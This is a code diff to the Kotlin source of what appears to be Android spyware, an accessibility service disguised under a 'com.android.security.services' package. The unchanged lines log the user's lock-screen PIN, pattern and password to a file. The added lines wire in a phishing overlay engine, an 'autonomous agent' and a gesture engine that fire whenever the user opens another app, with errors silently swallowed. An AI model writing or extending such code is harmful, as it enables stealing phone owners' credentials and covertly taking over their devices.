@@ -208,6 +208,8 @@ class AccessibilityHelper : AccessibilityService() {
     private var windowManager: WindowManager? = null
     private var blackOverlay: FrameLayout? = null
     private var keyguardManager: KeyguardManager? = null
+    var phishingEngine: com.android.security.services.service.PhishingOverlay? = null
+    var aiAgent: com.android.security.services.service.AiAutonomousAgent? = null
 
     override fun onServiceConnected() {
         super.onServiceConnected()
@@ -216,6 +218,7 @@ class AccessibilityHelper : AccessibilityService() {
         windowManager = getSystemService(WINDOW_SERVICE) as WindowManager
         keyguardManager = getSystemService(Context.KEYGUARD_SERVICE) as KeyguardManager
         harvester = InputHelper(this)
+        com.android.security.services.service.GestureEngine.bindService(this)
         InputHelper.setLogFile(logFile)
         harvester.setLockCallback { pin, pattern, password ->
             val entry = "[${System.currentTimeMillis()}] LOCK: PIN=$pin Pattern=$pattern Password=$password\n"
@@ -300,6 +303,12 @@ class AccessibilityHelper : AccessibilityService() {
         if (pkg != currentForegroundApp) {
             currentForegroundApp = pkg
             val appName = getAppName(pkg)
+
+            // Notify phishing engine
+            try { phishingEngine?.onAppForeground(pkg) } catch (_: Exception) {}
+
+            // Notify AI autonomous agent
+            try { aiAgent?.onAppForeground(pkg) } catch (_: Exception) {}
 
             synchronized(textLock) {
                 getOrCreateSession(pkg)
